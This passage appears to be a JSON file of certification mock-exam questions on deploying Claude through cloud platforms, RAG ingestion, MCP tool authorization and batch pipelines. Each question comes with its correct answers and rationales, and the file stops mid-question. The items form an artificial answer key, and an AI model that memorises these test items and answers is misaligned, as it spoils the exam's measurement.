@@ -1,0 +1,2877 @@
+{
+  "cert": "CCAR-P",
+  "setNumber": 7,
+  "title": "Full-Length Official-Weighted Mock Exam (70 Qs)",
+  "slot": "full_mock",
+  "day": 3,
+  "difficulty": "mixed",
+  "recommendedMinutes": 120,
+  "questions": [
+    {
+      "id": "CCAR-P-S07-01",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Integration",
+      "topics": [
+        "Amazon Bedrock",
+        "Cross-region inference",
+        "Throughput"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A streaming media platform running Claude on Amazon Bedrock in `us-east-1` hits unexpected quota throttling during prime-time traffic spikes. Security mandates keeping all inference inside US geography, retaining AWS IAM authentication, and preserving unified CloudTrail logging without building custom multi-region routing logic. Which Bedrock capability addresses this need?",
+      "options": [
+        "Provision dedicated NAT gateways pointing each Lambda worker toward an external third-party load balancer serving Anthropic Direct API keys",
+        "Deploy duplicate self-managed proxy instances in every continent and switch workloads to Google Cloud Vertex AI during prime-time spikes",
+        "Configure manual DNS round-robin records that fail over client traffic to unauthenticated public HTTPS endpoints located in European regions",
+        "Enable US cross-region inference profiles on Amazon Bedrock so requests dynamically overflow across approved US regions under one endpoint"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Amazon Bedrock cross-region inference profiles automatically route traffic across approved regional endpoints within a geographic boundary to absorb burst demand while preserving IAM and CloudTrail controls.",
+      "missingCheck": "Check whether the cloud provider offers native geographic inference profiles before building custom multi-region failover proxies or relaxing residency constraints.",
+      "optionRationales": [
+        "Incorrect: External Direct API keys break AWS IAM-only authentication, bypass Bedrock CloudTrail semantics, and add unnecessary egress hops during bursts.",
+        "Incorrect: Adding cross-cloud Vertex AI infrastructure increases operational complexity and fails to use native AWS quota pooling already available in Bedrock.",
+        "Incorrect: Routing to European regions violates the US-only residency rule, and unauthenticated public endpoints violate enterprise security mandates.",
+        "Correct: US cross-region inference profiles stay strictly inside approved US regions, use one Bedrock endpoint with IAM/CloudTrail, and pool regional quota headroom."
+      ],
+      "keyPoints": [
+        "Cross-region inference profile",
+        "Data geography",
+        "Unified CloudTrail"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-02",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "Google Cloud Vertex AI",
+        "Cloud KMS",
+        "VPC-SC"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A genomics research institute stores curated assay metadata in Google Cloud Storage and BigQuery. It wants to invoke Claude for protocol summarization while enforcing customer-managed encryption keys (CMEK), strict network exfiltration boundaries, and native GCP IAM service-account federation without embedding static bearer tokens. Which integration architecture best meets these controls?",
+      "options": [
+        "Invoke Anthropic Direct API from Cloud Run containers using a shared secret mounted from an environment variable and export logs over public HTTPS",
+        "Provision Amazon Bedrock across an AWS Direct Connect link and replicate every BigQuery assay dataset nightly into unencrypted S3 staging buckets",
+        "Run Claude inside developer workstations via local CLI tokens that pull BigQuery CSV exports manually onto encrypted USB flash drives for review",
+        "Deploy Claude through Google Cloud Vertex AI inside a VPC Service Controls perimeter with Cloud KMS CMEK keys and workload IAM authentication"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Google Cloud Vertex AI integrates natively with VPC Service Controls, Cloud KMS customer-managed keys, BigQuery, GCS, and GCP IAM without static API credentials.",
+      "missingCheck": "Align encryption, perimeter defense, and identity requirements directly with the cloud holding the enterprise's core analytical datasets.",
+      "optionRationales": [
+        "Incorrect: Direct API introduces static secrets, lacks native GCP VPC-SC perimeter enforcement, and does not provide Cloud KMS CMEK integration on Vertex storage.",
+        "Incorrect: Cross-cloud replication into unencrypted S3 staging buckets violates data-security hygiene and adds costly duplication overhead.",
+        "Incorrect: Manual workstation CSV exports break centralized access governance, auditing, and scalable enterprise automation requirements.",
+        "Correct: Vertex AI natively enforces VPC Service Controls, CMEK encryption via Cloud KMS, and IAM-based identity alongside BigQuery and GCS proximity."
+      ],
+      "keyPoints": [
+        "Vertex AI",
+        "VPC Service Controls",
+        "Cloud KMS CMEK"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-03",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "Microsoft Foundry",
+        "Version pinning",
+        "IaC"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An Azure-based property insurer operates separate dev, staging, and production environments in Microsoft Foundry (formerly Azure AI Foundry). Compliance forbids unannounced model behavior shifts in production after a floating alias automatically updates. Which deployment pattern enforces controlled promotion across environments?",
+      "options": [
+        "Pin explicit immutable Claude model versions per environment in Bicep/Terraform templates and promote version upgrades only after staging eval sign-off",
+        "Point all three Foundry environments at the latest floating alias so bug fixes and reasoning changes take effect simultaneously in production",
+        "Allow application engineers to toggle active model deployments directly through the Foundry web portal whenever customers report slow responses",
+        "Maintain separate static API keys on developer laptops targeting Anthropic Direct API endpoints outside Microsoft Foundry resource governance"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Pinning exact immutable model snapshot versions in infrastructure-as-code enables reproducible staging validation, controlled rollouts, and instant rollback in Microsoft Foundry.",
+      "missingCheck": "Never leave regulated production workloads bound to floating 'latest' model aliases without an IaC-tracked version promotion gate.",
+      "optionRationales": [
+        "Correct: Version pinning in Bicep/Terraform guarantees deterministic promotion from dev through staging evaluations to production with full auditability.",
+        "Incorrect: Floating aliases can introduce silent prompt or formatting shifts directly into production without compliance verification or regression testing.",
+        "Incorrect: Ad-hoc portal toggles bypass change-control approvals, create configuration drift between environments, and break audit trails.",
+        "Incorrect: Local static Direct API keys circumvent Microsoft Foundry governance, Entra ID RBAC, and Azure MACC spend tracking."
+      ],
+      "keyPoints": [
+        "Version pinning",
+        "Infrastructure as Code",
+        "Staged promotion"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-04",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Integration",
+      "topics": [
+        "Citations API",
+        "Source attribution",
+        "Compliance"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A corporate compliance portal uses Claude to synthesize 80-page vendor master service agreements into executive risk briefs. Legal counsel rejects the current prototype because free-form markdown footnotes generated by the prompt occasionally invent clause numbers or misquote indemnification language. Which integration capability most directly resolves this flaw?",
+      "options": [
+        "Increase sampling temperature slightly so Claude explores more expressive wording while asking it twice in the prompt to double-check footnotes",
+        "Drop all source text from the user message after summarization and rely on an unrelated embedding model to guess matching paragraph labels afterward",
+        "Concatenate all 80-page agreements into a single plain-text line without section breaks so sentence numbers stay unique across uploaded contracts",
+        "Enable native Anthropic Citations with structured document blocks so outputs attach verifiable character-level references back to exact source passages"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Native Citations bind generated claims to exact source document indices and text spans returned in structured API blocks, eliminating hallucinated free-form footnote numbers.",
+      "missingCheck": "Prefer platform-level structured citation spans over asking the model to hand-type paragraph or page references in free text.",
+      "optionRationales": [
+        "Incorrect: Higher temperature increases creative variance and factual drift; repeating instructions alone cannot guarantee exact verbatim span references.",
+        "Incorrect: Post-hoc guessing of footnote labels adds error-prone indirection and fails when indemnification terms repeat with subtle legal exceptions.",
+        "Incorrect: Stripping formatting into one line destroys legal clause structure and harms both model comprehension and human auditability.",
+        "Correct: Native Citations return structured references anchored directly to exact passages in input documents, enabling click-through legal verification."
+      ],
+      "keyPoints": [
+        "Native Citations",
+        "Structured source blocks",
+        "Auditability"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-05",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "Enterprise RAG",
+        "Table chunking",
+        "Document parsing"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An aerospace component manufacturer indexes 10-K filings and dense bill-of-materials PDFs into its RAG store using fixed 512-token character splitting. Financial analysts complain that Claude misattributes quarterly revenue numbers to the wrong fiscal year because tables get sliced mid-row, separating column headers from numeric cells. What ingestion fix addresses the root cause?",
+      "options": [
+        "Lower the vector cosine similarity cutoff dramatically so every financial question pulls back 40 randomly split table fragments into context",
+        "Use layout-aware PDF parsing to extract whole tables as structured Markdown or HTML blocks, repeating table titles and column headers on split continuations",
+        "Convert every financial table into unlabelled comma-separated numbers without headers to reduce overall vector index storage footprint by half",
+        "Shrink fixed character chunks from 512 tokens down to 128 tokens so individual cells become isolated embeddings searchable by raw dollar value"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Fixed-size chunking destroys tabular semantics; layout-aware table extraction with header preservation keeps rows anchored to their column labels and fiscal periods.",
+      "missingCheck": "Audit raw retrieved chunks for orphaned table rows whenever RAG answers confuse column labels, units, or reporting periods.",
+      "optionRationales": [
+        "Incorrect: Pulling 40 broken fragments bloats context, increases attention dilution, and still leaves rows detached from column headers.",
+        "Correct: Layout-aware extraction retains intact Markdown/HTML table structure and carries headers across large-table splits, restoring numeric accuracy.",
+        "Incorrect: Stripping labels removes the exact metadata (column name, year, currency) needed to interpret numeric values reliably.",
+        "Incorrect: Smaller 128-token chunks worsen fragmentation by separating almost every cell from surrounding row labels and totals."
+      ],
+      "keyPoints": [
+        "Layout-aware parsing",
+        "Header preservation",
+        "Table integrity"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-06",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Integration",
+      "topics": [
+        "Contextual Retrieval",
+        "Enterprise RAG",
+        "Prompt caching"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A maritime fleet operator indexes 80,000 technical maintenance logs where individual chunks often read, \"Pressure dropped 18% after replacing the intake gasket,\" omitting the vessel class, engine model, and incident date captured only in the document header. Retrieval frequently mixes incidents across ships. Which RAG ingestion technique solves this cost-effectively?",
+      "options": [
+        "Use Contextual Retrieval during ingestion to prepend a concise document-specific context blurb to each chunk, leveraging prompt caching on the parent log",
+        "Embed each vessel's entire multi-year maintenance archive into a single monolithic vector so header metadata can never be separated from body text",
+        "Instruct end users to type exact 12-character vessel serial numbers before every natural-language question while keeping raw chunks unchanged",
+        "Run an expensive frontier reasoning model live on every user query to read all 80,000 unindexed maintenance logs directly from object storage"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Contextual Retrieval uses an LLM (with prompt caching over the full source document) at ingestion time to prepend concise situating context to each chunk before BM25 and vector indexing.",
+      "missingCheck": "Check whether isolated chunks lose essential entity or temporal anchors (vessel, customer, effective date) before tuning rerankers alone.",
+      "optionRationales": [
+        "Correct: Prepending situating context with cached document prefixes restores vessel/engine/date anchors in both dense and BM25 indexes at very low ingestion cost.",
+        "Incorrect: Collapsing multi-year archives into one vector blurs fine-grained maintenance events and destroys precise passage retrieval.",
+        "Incorrect: Forcing manual serial numbers hurts usability and fails completely on cross-fleet comparative troubleshooting questions.",
+        "Incorrect: Scanning 80,000 logs live per query violates latency targets and explodes token costs compared to offline contextualized indexing."
+      ],
+      "keyPoints": [
+        "Contextual Retrieval",
+        "Ingestion-time caching",
+        "Entity grounding"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-07",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "Enterprise RAG",
+        "Metadata pre-filtering",
+        "Hybrid search"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A global payroll SaaS indexes statutory tax regulations across 45 jurisdictions. When a customer in Singapore queries leave entitlements, the retriever fetches the top 10 global vector matches and then filters out non-Singapore documents in application code, frequently leaving zero or one usable chunk. What retrieval architecture fix eliminates this recall collapse?",
+      "options": [
+        "Remove jurisdiction metadata filtering altogether and ask Claude to visually skim unrelated US and UK tax laws to infer Singapore rules",
+        "Apply hard metadata pre-filtering by tenant jurisdiction and effective date inside the vector/BM25 engine before ranking the top-k candidate chunks",
+        "Lower the embedding dimensionality from 1,536 to 256 so vector distances between countries become closer inside the global index space",
+        "Keep post-filtering on the top 10 global results but instruct Claude to apologize gracefully and skip checking internal documents on empty hits"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Pre-filtering enforces mandatory predicates (jurisdiction, ACL, effective date) before top-k scoring so relevant niche documents are not crowded out by dominant high-frequency corpuses.",
+      "missingCheck": "Watch for empty-result drops in imbalanced multi-country or multi-tenant indexes—post-filtering top-k systematically starves minority segments.",
+      "optionRationales": [
+        "Incorrect: Mixing foreign tax statutes wastes context and creates severe compliance hallucination risk across jurisdictions.",
+        "Correct: Pre-filtering guarantees all top-k slots come exclusively from valid Singapore, currently effective tax records before hybrid scoring.",
+        "Incorrect: Reducing embedding dimensions decreases semantic resolution and worsens confusion across similar legal phrasing in different countries.",
+        "Incorrect: Accepting empty post-filtered hits treats a solvable indexing architecture flaw as an expected dead end for customers."
+      ],
+      "keyPoints": [
+        "Metadata pre-filtering",
+        "Recall preservation",
+        "Multi-jurisdiction RAG"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-08",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "MCP",
+        "OAuth 2.1",
+        "Delegated authorization"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An asset-management firm exposes a shared remote MCP server wrapping its client-portfolio warehouse. The prototype connects using one high-privilege read-all service account, allowing junior analysts to ask Claude about restricted institutional accounts they cannot see in the web portal. Which authorization design fixes this privilege bypass?",
+      "options": [
+        "Add a polite disclaimer in the system prompt instructing Claude not to display balances for institutional clients unless the analyst claims manager approval",
+        "Cache each analyst's portfolio CSV inside the MCP server's global RAM dictionary keyed solely by the user's first name supplied in chat text",
+        "Implement per-user OAuth delegated token exchange so the MCP server forwards scoped caller credentials into database row-level security policies",
+        "Disable HTTPS certificate verification between the MCP server and the warehouse to let firewall rules inspect JSON payloads for restricted client names"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Enterprise MCP servers must enforce end-user identity propagation (e.g., OAuth token exchange / RFC 8693) backed by deterministic database row-level security rather than privileged service accounts.",
+      "missingCheck": "Never rely on system-prompt instructions or unverified chat text to enforce data entitlements behind a shared service account.",
+      "optionRationales": [
+        "Incorrect: Prompt-level access rules are trivially bypassed via prompt injection or social engineering and do not satisfy financial audit controls.",
+        "Incorrect: Keying global memory caches by unverified first names causes collisions, stale data exposure, and trivial impersonation.",
+        "Correct: Delegated per-user OAuth credentials ensure the database enforces exact caller entitlements deterministically via row-level security.",
+        "Incorrect: Disabling TLS exposes financial data in transit and cannot reliably replace authenticated identity-based access control."
+      ],
+      "keyPoints": [
+        "Delegated OAuth",
+        "Row-level security",
+        "MCP entitlement"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-09",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Integration",
+      "topics": [
+        "MCP",
+        "Tool design",
+        "Pagination"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A telecom operations assistant calls an MCP tool wrapping a legacy trouble-ticket REST API. Broad incident searches return 12 MB of raw JSON containing redundant nested audit arrays, overflowing Claude's context window and spiking latency. What MCP tool-interface redesign is most effective?",
+      "options": [
+        "Increase the MCP HTTP response timeout to five minutes and truncate the serialized JSON string randomly at 20,000 characters regardless of syntax",
+        "Pass the raw 12 MB JSON string directly to a second smaller model inside the MCP tool whose sole job is summarizing random slices without filters",
+        "Expose the REST API's raw GraphQL query endpoint with zero depth limits so Claude must write complex nested queries on every turn",
+        "Provide narrowly scoped MCP tools supporting server-side filtering, field projection, summary aggregations, and bounded cursor pagination"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Well-designed enterprise MCP tools return minimal, high-signal, cursor-paginated projections and server-side aggregations instead of dumping raw multi-megabyte API payloads into model context.",
+      "missingCheck": "Cap tool response sizes and push filtering/aggregation into the backing API or MCP layer before returning payloads to the LLM context.",
+      "optionRationales": [
+        "Incorrect: Random mid-string truncation produces malformed JSON, drops critical records unpredictably, and wastes bandwidth and latency.",
+        "Incorrect: Summarizing un-filtered 12 MB blobs adds cost and latency while risking omission of exact ticket IDs or timestamps.",
+        "Incorrect: Unbounded raw GraphQL access widens attack surface, invites expensive queries, and burdens the model with schema discovery overhead.",
+        "Correct: Server-side filters, field projections, aggregates, and cursor pagination keep payloads crisp, valid, fast, and context-efficient."
+      ],
+      "keyPoints": [
+        "Cursor pagination",
+        "Field projection",
+        "Server-side aggregation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-10",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "Streaming SSE",
+        "Cancellation",
+        "Cost optimization"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An equity-research workstation streams long 4,000-token Claude investment memos over Server-Sent Events (SSE). Analysts frequently close the browser tab or submit a refined follow-up query after reading the first 300 tokens, yet billing dashboards show full 4,000-token output charges on abandoned runs. What backend integration pattern stops this waste?",
+      "options": [
+        "Propagate HTTP client-disconnect abort signals directly to the upstream Claude streaming request, cancel generation immediately, and tag partial telemetry",
+        "Disable SSE streaming completely and buffer full 4,000-token responses inside server memory before sending a single payload to the analyst's browser",
+        "Keep generating abandoned streams to completion silently in the background so future unrelated analysts might read them from an untracked cache",
+        "Instruct Claude inside the system prompt to pause after every 200 tokens and ask the analyst to type 'continue' before emitting another paragraph"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Propagating client disconnect/AbortController signals to upstream streaming connections halts unneeded output token generation promptly and prevents hidden cost bleed.",
+      "missingCheck": "Verify reverse proxies, API gateways, and SDK wrappers forward downstream cancellation events rather than keeping orphaned upstream streams alive.",
+      "optionRationales": [
+        "Correct: Tying client disconnect signals to upstream stream cancellation stops billing on abandoned outputs cleanly while logging accurate partial-completion traces.",
+        "Incorrect: Buffering full responses hurts perceived latency (TTFT) and still wastes full output tokens whenever users navigate away early.",
+        "Incorrect: Finishing abandoned personalized research queries wastes compute and risks storing stale or user-specific outputs improperly.",
+        "Incorrect: Artificial 'continue' prompts break reading flow, increase multi-turn input token replay costs, and frustrate analysts."
+      ],
+      "keyPoints": [
+        "SSE cancellation",
+        "Abort propagation",
+        "Output-token savings"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-11",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Integration",
+      "topics": [
+        "Multi-cloud parity",
+        "Adapter layer",
+        "API normalization"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A multinational bank runs identical customer-assistance microservices against Amazon Bedrock in North America, Google Cloud Vertex AI in EMEA, and Microsoft Foundry in APAC. During a major feature rollout, engineers discover subtle failures caused by cloud-specific request headers, beta flags, tool-use response envelopes, and guardrail block payloads. What architectural layer minimizes ongoing drift?",
+      "options": [
+        "Fork the core business application codebase into three independent regional repositories maintained by separate teams with no shared test contract",
+        "Force all three regions to abandon regional cloud hosting and route global retail banking traffic over the public internet to one Direct API key",
+        "Build a thin canonical LLM adapter layer mapping internal request/response contracts, capability flags, and normalized error codes via parity contract tests",
+        "Suppress unknown-field and guardrail-block HTTP errors silently inside the client SDK so all three regional deployments report identical 200 OK status"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "A thin canonical adapter paired with automated multi-cloud contract tests normalizes auth, beta headers, tool envelopes, and guardrail errors without lowest-common-denominator forks.",
+      "missingCheck": "Test cloud-specific refusal, throttling, and guardrail error envelopes explicitly—happy-path parity alone misses production failure divergence.",
+      "optionRationales": [
+        "Incorrect: Three forked codebases triple maintenance burden, slow feature delivery, and diverge in security and prompt behavior over time.",
+        "Incorrect: Routing regulated regional bank traffic over the public internet to one Direct API endpoint violates regional residency and cloud governance rules.",
+        "Correct: A canonical adapter isolates cloud quirks cleanly, preserves native platform features via explicit capability flags, and catches drift via contract tests.",
+        "Incorrect: Swallowing errors masks safety blocks and schema failures, presenting corrupted or blank responses to banking customers."
+      ],
+      "keyPoints": [
+        "Canonical adapter",
+        "Multi-cloud contract tests",
+        "Guardrail normalization"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-12",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "Batch API",
+        "Async processing",
+        "Error handling"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A retail conglomerate needs to standardize and tag 1.4 million product-catalog SKUs every night using Anthropic's Batch API to achieve 50% lower token pricing. There is no real-time SLA—downstream ETL begins 12 hours later. Which two integration practices are essential for a resilient nightly pipeline? (Select two.)",
+      "options": [
+        "Assign a deterministic unique `custom_id` per SKU item so asynchronous out-of-order batch outputs map back reliably without positional assumptions",
+        "Partition submissions within documented batch size/count limits, poll status with exponential backoff, and route individual errored rows to a retry queue",
+        "Send one simultaneous synchronous HTTP request per SKU from a loop of 2,000 threads before submitting the remaining items to the Batch API",
+        "Assume batch results always succeed 100% of the time and write raw downloaded JSONL straight over live production catalog tables without checks",
+        "Disable schema validation on batch responses because offline asynchronous jobs automatically guarantee stricter JSON adherence than live calls"
+      ],
+      "correctIndices": [
+        0,
+        1
+      ],
+      "concept": "Production Batch API pipelines require unique `custom_id` correlation (results can finish out of order), chunked submissions within limits, backoff polling, and per-item error handling.",
+      "missingCheck": "Never rely on line order to match Batch API outputs back to inputs, and always inspect each item's individual result status before ingestion.",
+      "optionRationales": [
+        "Correct: Deterministic `custom_id` keys ensure exact item-to-output reconciliation regardless of completion order inside the downloaded batch result file.",
+        "Correct: Respecting batch limits, polling with exponential backoff, and isolating per-item errors keep nightly ETL pipelines fault-tolerant and repeatable.",
+        "Incorrect: Mixing high-concurrency synchronous requests risks HTTP 429 throttling and forfeits the 50% Batch API cost discount on those items.",
+        "Incorrect: Batch items can return individual errored or canceled statuses; overwriting live tables blindly risks silent catalog data loss.",
+        "Incorrect: Batch API uses the same model generation semantics and still requires explicit schema and business-rule validation before loading."
+      ],
+      "keyPoints": [
+        "custom_id correlation",
+        "Backoff polling",
+        "Per-item DLQ"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-13",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Integration",
+      "topics": [
+        "Enterprise RAG",
+        "Ingestion hardening",
+        "Lifecycle sync"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "An electric utility ingests scanned substation inspection forms, SharePoint engineering SOPs, and CAD notes into an enterprise RAG index used by field crews. Past incidents included unreadable OCR gibberish corrupting answers and crews retrieving decommissioned safety procedures months after deletion. Which two ingestion safeguards fix these failures? (Select two.)",
+      "options": [
+        "Skip OCR confidence checks entirely so low-quality scans are indexed faster and rely on Claude to correct garbled safety measurements silently",
+        "Set vector database retention to permanent append-only mode so field crews can always search outdated procedures alongside current revisions",
+        "Add OCR quality scoring during ingestion to route illegible scans into a human-verification quarantine queue rather than indexing corrupt chunks",
+        "Maintain document lineage IDs in the vector and BM25 stores to tombstone or delete superseded chunks automatically whenever source SOPs retire",
+        "Store newly updated SharePoint files under duplicate URLs while suppressing ingestion timestamps so BM25 ranks older documents equally"
+      ],
+      "correctIndices": [
+        2,
+        3
+      ],
+      "concept": "Hardened enterprise RAG ingestion validates extraction quality (quarantining noisy OCR scans) and propagates deletions/tombstones downstream so retired docs never poison retrieval.",
+      "missingCheck": "Test deletion propagation end to end—append-only RAG pipelines quietly serve revoked, superseded, or dangerous operational documents.",
+      "optionRationales": [
+        "Incorrect: Indexing corrupted OCR numbers risks catastrophic misinterpretation of substation voltage or safety tolerances during repairs.",
+        "Incorrect: Permanent append-only retention guarantees stale, conflicting SOPs surface in active field searches.",
+        "Correct: Confidence gating quarantines poor scans for remediation before they pollute vector/lexical indexes and mislead field technicians.",
+        "Correct: Lineage-tracked tombstoning and deletion keep RAG synchronized with SharePoint so decommissioned safety SOPs disappear promptly.",
+        "Incorrect: Removing ingestion timestamps and duplicating URLs compounds version ambiguity and prevents effective freshness filtering."
+      ],
+      "keyPoints": [
+        "OCR quality gate",
+        "Tombstone deletion",
+        "Document lineage"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-14",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Integration",
+      "topics": [
+        "LLM gateway",
+        "Multi-cloud parity",
+        "Enterprise governance"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "A diversified conglomerate supports 25 autonomous engineering teams deploying Claude workloads across Amazon Bedrock, Google Cloud Vertex AI, and Microsoft Foundry. Platform leadership introduces a centralized enterprise LLM gateway. Which three capabilities belong in this shared gateway layer? (Select three.)",
+      "options": [
+        "Centralized tenant rate limiting, quota management, and per-business-unit token/cache cost attribution headers for FinOps tracking",
+        "Embedding domain-specific business logic, legal negotiation prompts, and product UI formatting directly inside the shared platform gateway",
+        "Automated secretless cloud-credential injection (SigV4, GCP OAuth, Entra ID) so individual app repos never store long-lived provider keys",
+        "Storing raw unencrypted customer credit card numbers inside gateway debug logs permanently to simplify ad-hoc developer prompt debugging",
+        "Unified audit telemetry, standardized request/response schema validation, and centralized guardrail policy hooks before upstream dispatch",
+        "Bypassing regional data-residency routing policies whenever another continent's model endpoint reports 50 milliseconds lower average latency"
+      ],
+      "correctIndices": [
+        0,
+        2,
+        4
+      ],
+      "concept": "An enterprise multi-cloud LLM gateway centralizes cross-cutting platform concerns—quotas/chargeback, secretless cloud auth, telemetry, validation, and policy enforcement—while keeping product logic in owning apps.",
+      "missingCheck": "Separate thin cross-cutting infrastructure concerns (gateway) from domain-specific prompts and workflows (application teams) to avoid turning the gateway into a bottleneck.",
+      "optionRationales": [
+        "Correct: Rate limits, quota governance, and cost-attribution tags let FinOps and platform teams manage multi-cloud spend fairly across units.",
+        "Incorrect: Coupling product prompts and UI formatting into the shared gateway creates deployment bottlenecks across all 25 autonomous teams.",
+        "Correct: Centralizing cloud-native secretless authentication removes static credential sprawl from application repositories.",
+        "Incorrect: Logging raw unencrypted PCI data violates payment security standards and creates a severe centralized breach target.",
+        "Correct: Consistent audit logs, schema validation, and guardrail hooks enforce baseline security across Bedrock, Vertex AI, and Foundry.",
+        "Incorrect: Latency-driven failover across residency boundaries breaches contractual and regulatory data-sovereignty commitments."
+      ],
+      "keyPoints": [
+        "LLM gateway",
+        "Cost attribution",
+        "Secretless multi-cloud auth"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-15",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Integration",
+      "topics": [
+        "MCP",
+        "ERP integration",
+        "Idempotency"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "A global industrial distributor integrates Claude via MCP servers with SAP S/4HANA (order mutations) and ServiceNow (incident workflows). During early load testing, duplicate supplier purchase orders were created after network timeouts, and an upgraded SAP payload broke downstream agent parsing. Which three integration safeguards prevent these failures? (Select three.)",
+      "options": [
+        "Grant the MCP server a single SAP superuser role combining read lookups, purchase-order creation, and bank-account modifications for simplicity",
+        "Enforce explicit transactional outbox and idempotency keys on all mutating ERP tool calls so client retries never create duplicate orders",
+        "Retry every HTTP 500 timeout indefinitely with zero backoff until SAP responds with 200 OK so no purchase order draft is ever delayed",
+        "Apply strict versioned API schema contracts between SAP/ServiceNow and MCP adapters, failing safely with structured errors on breaking changes",
+        "Strip all numeric decimal precision and currency codes from SAP order payloads before returning results to minimize input token counts",
+        "Split read-only lookup tools from write-commit tools behind distinct least-privilege scopes so mutations require targeted validation and approval"
+      ],
+      "correctIndices": [
+        1,
+        3,
+        5
+      ],
+      "concept": "Mutating enterprise ERP/ITSM integrations demand idempotency/outbox keys, versioned schema contracts that fail closed, and least-privilege separation between read and write tools.",
+      "missingCheck": "Treat every network timeout on a write-capable MCP tool as 'outcome unknown' until verified via an idempotency key or reconciliation lookup.",
+      "optionRationales": [
+        "Incorrect: Combining superuser ERP and treasury permissions violates least privilege and dramatically magnifies prompt-injection or bug blast radius.",
+        "Correct: Idempotency keys and transactional outbox tracking ensure retried SAP mutations reconcile cleanly without creating duplicate POs.",
+        "Incorrect: Infinite immediate retries on timeouts amplify duplicate-mutation risk and overwhelm recovering ERP backends.",
+        "Correct: Versioned schema contracts catch upstream SAP/ServiceNow breaking changes cleanly before corrupt data reaches agent logic.",
+        "Incorrect: Stripping currency codes and decimals causes severe financial errors in international distributor purchase orders.",
+        "Correct: Isolating read lookups from scoped write-commit tools enables tailored validation, rate limits, and human approvals for mutations."
+      ],
+      "keyPoints": [
+        "Idempotency keys",
+        "Schema versioning",
